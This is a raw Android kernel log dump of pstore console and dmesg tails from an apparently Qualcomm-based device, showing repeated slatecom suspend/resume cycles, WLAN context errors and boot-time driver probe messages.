+[-] PS| [  159.594425][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  164.694833][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  164.707354][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  164.723283][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  164.724303][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  164.734845][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  164.771593][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  164.771636][ T1363] [kworke][0x34407c23aeff][03:45:09.551296] qca_cld3_wlan: [1363:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  164.781777][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  164.782457][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  164.825179][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  166.095334][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  166.112218][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  166.128389][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  166.129630][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  166.140934][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  166.187322][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  166.187670][    T8] [kworke][0x344084283c7c][03:45:16.557343] qca_cld3_wlan: [8:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  166.200614][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  166.201256][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  166.255775][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  166.431376][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  166.449468][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  166.449492][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  166.454624][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  166.465148][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  166.500842][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  166.500914][ T1363] [kworke][0x3440ce89732c][03:46:21.551351] qca_cld3_wlan: [1363:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  166.512253][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  166.513038][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  166.552769][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  166.658436][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  166.672857][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  166.672898][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  166.681593][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  166.692651][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  166.736226][    T8] [kworke][0x3440d5684121][03:46:27.554737] qca_cld3_wlan: [8:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  166.736452][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  166.749708][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  166.750896][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  166.800093][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  166.972295][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  166.986691][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  166.986713][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  166.991849][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  167.002255][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  167.039030][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  167.039034][ T1363] [kworke][0x3441a48a4e80][03:49:28.550329] qca_cld3_wlan: [1363:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  167.049537][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  167.050213][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  167.100033][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  172.223194][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  172.238183][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  172.254288][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  172.255522][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  172.267017][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  172.314605][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  172.314744][ T1363] [kworke][0x3441e0618fc6][03:50:20.840053] qca_cld3_wlan: [1363:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  172.324182][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  172.325079][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  172.375541][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  181.565149][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  181.586411][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  181.604530][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  181.605642][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  181.616620][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  181.661232][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  181.661278][    T8] [kworke][0x34422e44bf32][03:51:28.899138] qca_cld3_wlan: [8:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  181.670262][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  181.670994][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  181.712057][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  186.345190][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  186.363197][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  186.381257][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  186.383154][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  186.397053][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  186.455285][   T10] [kworke][0x344234744486][03:51:34.304223] qca_cld3_wlan: [10:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  186.455318][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  186.460346][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  186.537277][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  186.675468][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  186.691042][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  186.691079][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  186.696654][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  186.707892][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  186.751453][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  186.751612][ T1363] [kworke][0x344303e10659][03:54:35.554807] qca_cld3_wlan: [1363:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  186.768992][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  186.769825][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  186.812947][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  212.604758][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  212.622765][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  212.640861][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  212.642064][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  212.653370][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  212.695749][ T1363] [kworke][0x344331a6979a][03:55:15.550770] qca_cld3_wlan: [1363:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  212.695789][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  212.712715][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  212.713604][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  212.753036][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  212.868662][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  212.888429][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  212.888473][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  212.894105][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  212.905790][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  212.953671][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  212.953882][  T241] [kworke][0x344365b9e955][03:56:01.055007] qca_cld3_wlan: [241:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  212.960153][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  212.960951][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  213.005408][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  213.183721][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  213.201909][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  213.201945][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  213.207746][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  213.219478][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  213.265613][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  213.265840][  T241] [kworke][0x34441e4c7580][03:58:42.336876] qca_cld3_wlan: [241:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  213.273102][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  213.274012][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  213.311136][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  225.243658][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  225.257563][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  225.276270][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  225.277943][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  225.293022][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  225.338157][  T241] [kworke][0x34447923f4ba][04:00:01.715639] qca_cld3_wlan: [241:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  225.338184][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  225.346178][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  225.347355][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  225.394537][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  228.583490][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  228.598058][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  228.618875][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  228.620781][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  228.634814][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  228.695019][  T241] [kworke][0x3444d28c10da][04:01:19.840387] qca_cld3_wlan: [241:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  228.695273][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  228.705880][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  228.708222][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  228.757641][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  233.766540][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  233.779576][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  233.797395][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  233.798477][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  233.811747][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  233.849163][  T241] [kworke][0x3444dca1ac8a][04:01:28.652276] qca_cld3_wlan: [241:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  233.849275][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  233.856663][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] PS| [  233.857396][ T4321] [slatecom_pm_complete]: entry
+[-] PS| [  233.895342][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :4
+[-] PS| [  238.953791][ T4321] [slatecom_pm_notifier]: slatecom_pm_notifier :3
+[-] PS| [  238.967610][ T4321] [slatecom_pm_prepare]: ENTRY
+[-] PS| [  238.983019][ T4321] [slatecom_transfer]: OK_TO_SLEEP Flag is set
+[-] PS| [  238.983992][ T4321] [slatecom_pm_suspend]: entry
+[-] PS| [  238.994180][ T4321] spi_geni 4a90000.spi: spi_geni_suspend: Force suspend
+[-] PS| [  239.028144][ T4321] [slatecom_pm_resume]: entry
+[-] PS| [  239.028198][  T241] [kworke][0x34457579af8a][04:03:42.209223] qca_cld3_wlan: [241:E:QDF] __cds_get_context: Module ID 61 context is Null (via _wlan_hdd_cfg80211_resume_wlan)
+[-] PS| [  239.034497][ T4321] [slatecom_pm_resume]: Slatecom resumed with : 0
+[-] pstore: /sys/fs/pstore/console-ramoops-0 tail done (400 of 664 lines)
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 -> 65535 bytes, dumping tail
+[-] PS| <4>[    5.932281][  T274] 
+[-] PS| <4>[    5.932296][  T274] **********************************************************
+[-] PS| <4>[    5.932307][  T274] **   NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE   **
+[-] PS| <4>[    5.932311][  T274] **                                                      **
+[-] PS| <4>[    5.932315][  T274] ** trace_printk() being used. Allocating extra memory.  **
+[-] PS| <4>[    5.932319][  T274] **                                                      **
+[-] PS| <4>[    5.932323][  T274] ** This means that this is a DEBUG kernel and it is     **
+[-] PS| <4>[    5.932326][  T274] ** unsafe for production use.                           **
+[-] PS| <4>[    5.932330][  T274] **                                                      **
+[-] PS| <4>[    5.932334][  T274] ** If you see this message and you are not debugging    **
+[-] PS| <4>[    5.932338][  T274] ** the kernel, report this immediately to your vendor!  **
+[-] PS| <4>[    5.932341][  T274] **                                                      **
+[-] PS| <4>[    5.932345][  T274] **   NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE   **
+[-] PS| <4>[    5.932348][  T274] **********************************************************
+[-] PS| <3>[    5.946523][  T274] spf_core_platform_driver_probe
+[-] PS| <6>[    5.949770][  T248] qcrypto 1b20000.qcrypto: Adding to iommu group 9
+[-] PS| <6>[    5.982977][  T246] qce 1b20000.qcedev:qcom_cedev_ns_cb: Adding to iommu group 10
+[-] PS| <6>[    5.991589][  T246] qce 1b20000.qcedev:qcom_cedev_s_cb: Adding to iommu group 11
+[-] PS| <6>[    6.006891][  T248] QCE50: __qce_get_device_tree_data: CE operating frequency is not defined, setting to default 100MHZ
+[-] PS| <6>[    6.007429][  T248] qcrypto 1b20000.qcrypto: QTI Crypto 5.6.0 device found @0x1b20000
+[-] PS| <6>[    6.007697][  T248] QCE50: qce_sps_init:  QTI MSM CE-BAM at 0x0000000001b04000 irq 16
+[-] PS| <6>[    6.009756][  T248] qcrypto 1b20000.qcrypto: qcrypto-ecb-aes
+[-] PS| <6>[    6.009790][  T248] qcrypto 1b20000.qcrypto: qcrypto-cbc-aes
+[-] PS| <6>[    6.009801][  T248] qcrypto 1b20000.qcrypto: qcrypto-ctr-aes
+[-] PS| <6>[    6.009812][  T248] qcrypto 1b20000.qcrypto: qcrypto-ecb-des
+[-] PS| <6>[    6.009822][  T248] qcrypto 1b20000.qcrypto: qcrypto-cbc-des
+[-] PS| <6>[    6.009832][  T248] qcrypto 1b20000.qcrypto: qcrypto-ecb-3des
+[-] PS| <6>[    6.009843][  T248] qcrypto 1b20000.qcrypto: qcrypto-cbc-3des
+[-] PS| <6>[    6.009854][  T248] qcrypto 1b20000.qcrypto: qcrypto-xts-aes
+[-] PS| <6>[    6.009866][  T248] qcrypto 1b20000.qcrypto: qcrypto-sha1
+[-] PS| <6>[    6.009877][  T248] qcrypto 1b20000.qcrypto: qcrypto-sha256
+[-] PS| <6>[    6.009888][  T248] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha1-cbc-aes
+[-] PS| <6>[    6.009900][  T248] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha1-cbc-des
+[-] PS| <6>[    6.009911][  T248] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha1-cbc-3des
+[-] PS| <6>[    6.009922][  T248] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha256-cbc-aes
+[-] PS| <6>[    6.009934][  T248] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha256-cbc-des
+[-] PS| <6>[    6.009946][  T248] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha256-cbc-3des
+[-] PS| <6>[    6.009965][  T248] qcrypto 1b20000.qcrypto: qcrypto-hmac-sha1
+[-] PS| <6>[    6.009977][  T248] qcrypto 1b20000.qcrypto: qcrypto-hmac-sha256
+[-] PS| <6>[    6.009990][  T248] qcrypto 1b20000.qcrypto: qcrypto-aes-ccm
+[-] PS| <6>[    6.010001][  T248] qcrypto 1b20000.qcrypto: qcrypto-rfc4309-aes-ccm
+[-] PS| <4>[    6.019249][  T226] genirq: irq_chip msmgpio did not update eff. affinity mask of irq 172
+[-] PS| <6>[    6.019559][  T226] remoteproc remoteproc2: soc:qcom,rproc-slate is available
+[-] PS| <6>[    6.085078][  T298] audio_notifier_reg_service: service SSR_COMPANION_CHIP is in use
+[-] PS| <6>[    6.174862][  T293] bt_dt_parse_vreg_info: qcom,bt-vdd-pa is not provided in device tree
+[-] PS| <4>[    6.174887][  T293] bt-reset-gpio not provided in devicetree
+[-] PS| <3>[    6.174895][  T293] bt_power_populate_dt_pinfo: wl-reset-gpio not provided in device tree
+[-] PS| <4>[    6.174914][  T293] bt-sw-ctrl-gpio not provided in devicetree
+[-] PS| <4>[    6.174922][  T293] bt-debug-gpio not provided in devicetree
+[-] PS| <4>[    6.174930][  T293] xo-clk-gpio not provided in devicetree
+[-] PS| <3>[    6.174934][  T293] bt_dt_parse_clk_info: clocks is not provided in device tree
+[-] PS| <4>[    6.174941][  T293] bt_power_populate_dt_pinfo: clock not provided in device tree
+[-] PS| <3>[    6.175136][  T293] btpower_aop_mbox_init: failed to get mbox channel
+[-] PS| <6>[    6.269170][  T304] CLD80211: Initializing
+[-] PS| <6>[    6.273284][  T309] coresight-dummy soc:modem_rfxe: Dummy device initialized
+[-] PS| <6>[    6.274202][  T309] coresight-dummy soc:snoc: Dummy device initialized
+[-] PS| <6>[    6.274684][  T309] coresight-dummy soc:tpdm@8a26000: Dummy device initialized
+[-] PS| <6>[    6.275168][  T309] coresight-dummy soc:tpdm@899c000: Dummy device initialized
+[-] PS| <6>[    6.284685][  T257] icnss2 c800000.qcom,icnss: Adding to iommu group 12
+[-] PS| <6>[    6.321792][  T365] btfm_slim_probe: name = 217:221:1:0   
+[-] PS| <6>[    6.321812][  T365] btfm_slim_probe: name = btfmslim_slave
+[-] PS| <3>[    6.321817][  T365] btfm_slim_probe: is_laddr_valid is true
+[-] PS| <3>[    6.321939][  T365] btfmslim-driver btfmslim_slave: 
+[-] PS| <6>[    6.333202][  T257] icnss2: Recursive recovery allowed for WLAN
+[-] PS| <6>[    6.333223][  T257] cnss_prealloc: assign cnss pool for device id 0xabcd
+[-] PS| <6>[    6.333320][  T257] cnss_prealloc: created mempool cnss-pool-8k of min size 2 * 8192
+[-] PS| <6>[    6.333434][  T257] cnss_prealloc: created mempool cnss-pool-16k of min size 10 * 16384
+[-] PS| <6>[    6.333581][  T257] cnss_prealloc: created mempool cnss-pool-32k of min size 8 * 32768
+[-] PS| <6>[    6.333711][  T257] cnss_prealloc: created mempool cnss-pool-64k of min size 4 * 65536
+[-] PS| <6>[    6.333846][  T257] cnss_prealloc: created mempool cnss-pool-128k of min size 2 * 131072
+[-] PS| <3>[    6.334642][  T257] icnss2: SLATE rfa is enabled
+[-] PS| <6>[    6.341795][  T312] coresight coresight-stm: STM32 initialized
+[-] PS| <6>[    6.385030][  T257] icnss2: PDR registration happened
+[-] PS| <6>[    6.385394][  T257] icnss2: Platform driver probed successfully
+[-] PS| <6>[    6.516602][  T242] msmdrm_smmu soc:qcom,smmu_sde_unsec_cb: Adding to iommu group 13
+[-] PS| <6>[    6.521720][  T242] [drm] probing device qcom,smmu_sde_unsec
+[-] PS| <6>[    6.521742][  T242] [drm] Created domain mdp_ns, secure=0
+[-] PS| <6>[    6.522529][  T242] msmdrm_smmu soc:qcom,smmu_sde_sec_cb: Adding to iommu group 14
+[-] PS| <6>[    6.537237][  T242] [drm] probing device qcom,smmu_sde_sec
+[-] PS| <6>[    6.537257][  T242] [drm] Created domain mdp_s, secure=1
+[-] PS| <6>[    6.539530][  T242] [drm:sde_dbg_init:2672] evtlog_status: enable:11, panic:1, dump:2
+[-] PS| <4>[    6.542425][  T242] dsi_phy 5e94400.qcom,mdss_dsi_phy0: supply gdsc not found, using dummy regulator
+[-] PS| <6>[    6.542790][  T242] [drm:dsi_pll_init [msm_drm]] [msm-dsi-info]: DSI_PLL_0: DSI pll label = dsi_pll_5nm
+[-] PS| <6>[    6.544320][  T242] [drm:dsi_pll_init [msm_drm]] [msm-dsi-info]: DSI_PLL_0: PLL SSC enabled
+[-] PS| <6>[    6.546408][  T242] dsi_pll_init: PLL base=000000008aa9a873
+[-] PS| <6>[    6.547034][  T242] [drm:dsi_pll_clock_register_5nm [msm_drm]] [msm-dsi-info]: DSI_PLL_0: Registered clocks successfully
+[-] PS| <6>[    6.548712][  T242] [drm:dsi_phy_driver_probe [msm_drm]] [msm-dsi-info]: DSI_0: Probe successful
+[-] PS| <4>[    6.578718][  T242] drm_dsi_ctrl 5e94000.qcom,mdss_dsi0_ctrl: supply refgen not found, using dummy regulator
+[-] PS| <6>[    6.579315][  T242] [drm:dsi_ctrl_dev_probe [msm_drm]] [msm-dsi-info]: dsi-ctrl-0: Probe successful
+[-] PS| <6>[    6.893726][  T367] msm_geni_serial 4a94000.qcom,qup_uart: Wakeup byte 0xfd
+[-] PS| <5>[    6.924178][  T262] cfg80211: Loading compiled-in X.509 certificates for regulatory database
+[-] PS| <6>[    6.977205][  T367] msm_geni_serial 4a94000.qcom,qup_uart: Serial port0 added.FifoSize 64 is_console0
+[-] PS| <3>[    6.997431][  T262] cfg80211: Problem loading in-kernel X.509 certificate (-13)
+[-] PS| <4>[    6.997606][  T335] platform regulatory.0: Direct firmware load for regulatory.db failed with error -2
+[-] PS| <4>[    6.997619][  T335] platform regulatory.0: Falling back to sysfs fallback for: regulatory.db
+[-] PS| <6>[    7.026785][  T390] PMIC PON log: Reset Trigger: PS_HOLD
+[-] PS| <6>[    7.026819][  T390] PMIC PON log: Reset Type: WARM_RESET
+[-] PS| <6>[    7.026890][  T390] PMIC PON log: Reset Trigger: PS_HOLD
+[-] PS| <6>[    7.026907][  T390] PMIC PON log: Reset Type: HARD_RESET
+[-] PS| <6>[    7.026939][  T390] PMIC PON log: PON Trigger: HARD_RESET
+[-] PS| <6>[    7.027009][  T390] PMIC PON log: Reset Trigger: PS_HOLD
+[-] PS| <6>[    7.027026][  T390] PMIC PON log: Reset Type: WARM_RESET
+[-] PS| <6>[    7.027105][  T390] PMIC PON log: Reset Trigger: PS_HOLD
+[-] PS| <6>[    7.027124][  T390] PMIC PON log: Reset Type: HARD_RESET
+[-] PS| <6>[    7.027155][  T390] PMIC PON log: PON Trigger: HARD_RESET
+[-] PS| <6>[    7.028304][  T367] msm_geni_serial 4a94000.qcom,qup_uart: gsi_mode:0
+[-] PS| <6>[    7.028332][  T367] 4a94000.qcom,qup_uart: ttyHS0 at MMIO 0x4a94000 (irq = 154, base_baud = 0) is a MSM
+[-] PS| <6>[    7.046468][  T367] modprobe (367) used greatest stack depth: 10464 bytes left
+[-] PS| <6>[    7.176918][   T66] slatecom_dev:slate_daemon_probe success
+[-] PS| <6>[    7.176999][   T66] slatecom_dev:subsys registration for id = 0, ssr domain = slatefw
+[-] PS| <6>[    7.177008][   T66] slatecom_dev:subsys registration for id = 1, ssr domain = mpss
+[-] PS| <6>[    7.177014][   T66] slatecom_dev:subsys registration for id = 2, ssr domain = lpass
+[-] PS| <6>[    7.177888][   T66] input: gpio-keys as /devices/platform/soc/soc:gpio_keys/input/input4
+[-] PS| <3>[    7.199394][   T66] OF: graph: no port node found in /soc/qcom,dsi-display-primary
+[-] PS| <6>[    7.221591][   T66] [drm:dsi_display_bind [msm_drm]] [msm-dsi-info]: Successfully bind display panel 'qcom,mdss_dsi_rm69090_amoled_178_cmd '
+[-] PS| <6>[    7.222443][   T66] msm_drm 5e00000.qcom,mdss_mdp: bound soc:qcom,dsi-display-primary (ops dsi_display_comp_ops [msm_drm])
+[-] PS| <6>[    7.223282][   T66] msm_drm 5e00000.qcom,mdss_mdp: bound soc:qcom,smmu_sde_unsec_cb (ops msm_smmu_comp_ops [msm_drm])
+[-] PS| <6>[    7.224149][   T66] [drm] mapped mdp address space @0000000000000000
+[-] PS| <6>[    7.226992][   T66] [drm:_sde_lm_noise_parse_dt:2834] noise: prop doesnt exist 0 0
+[-] PS| <3>[    7.227279][   T66] [drm:_sde_vbif_populate_qos_parsing:3651] [sde error]invalid qos table for client:0, prop:9
+[-] PS| <6>[    7.227337][   T66] [drm:_sde_kms_hw_init_blocks:4922] sde hardware revision:0x60080000
+[-] PS| <6>[    7.228376][   T66] [drm:dsi_panel_get_mode [msm_drm]] [msm-dsi-info]: default topology: lm: 1 comp_enc:0 intf: 1
+[-] PS| <6>[    7.242265][  T382] msm_vidc_v4l2 5a00000.qcom,vidc:non_secure_cb: Adding to iommu group 15
+[-] PS| <6>[    7.250482][  T382] msm_vidc_v4l2 5a00000.qcom,vidc:secure_bitstream_cb: Adding to iommu group 16
+[-] PS| <6>[    7.257067][  T380] msm_sharedmem: msm_sharedmem_probe: Device created for client 'rmtfs'
+[-] PS| <6>[    7.266038][  T382] msm_vidc_v4l2 5a00000.qcom,vidc:secure_pixel_cb: Adding to iommu group 17
+[-] PS| <6>[    7.274331][  T382] msm_vidc_v4l2 5a00000.qcom,vidc:secure_non_pixel_cb: Adding to iommu group 18
+[-] PS| <6>[    7.294310][   T66] [drm] cont_splash enabled in 1 of 1 display(s)
+[-] PS| <6>[    7.294903][   T66] [drm:dsi_ctrl_isr_configure [msm_drm]] [msm-dsi-info]: dsi-ctrl-0: IRQ 174 registered
+[-] PS| <6>[    7.298288][   T66] [drm] Initialized msm_drm 1.4.0 20130625 for 5e00000.qcom,mdss_mdp on minor 0
+[-] PS| <5>[    7.298503][   T54] audit: type=1400 audit(2991190.607:5): avc:  denied  { sys_admin } for  pid=66 comm="kworker/u8:2" capability=21  scontext=u:r:kernel:s0 tcontext=u:r:kernel:s0 tclass=capability permissive=0
+[-] PS| <6>[    7.299291][   T66] disp_cc-monaco 5f00000.clock-controller: sync-state
+[-] PS| <14>[    7.309093][    T1] init: Command 'symlink /storage/self/primary /mnt/sdcard' action=init (/system/etc/init/hw/init.rc:317) took 80ms and succeeded
+[-] PS| <14>[    7.425370][    T1] init: Command 'write /proc/sys/net/ipv4/ping_group_range 0 2147483647' action=init (/system/etc/init/hw/init.rc:335) took 108ms and succeeded
+[-] PS| <6>[    7.474266][  T357] RNDIS_IPA module is loaded.
+[-] PS| <14>[    7.513373][    T1] init: Command 'write /proc/sys/net/ipv6/fwmark_reflect 1' action=init (/system/etc/init/hw/init.rc:346) took 84ms and succeeded
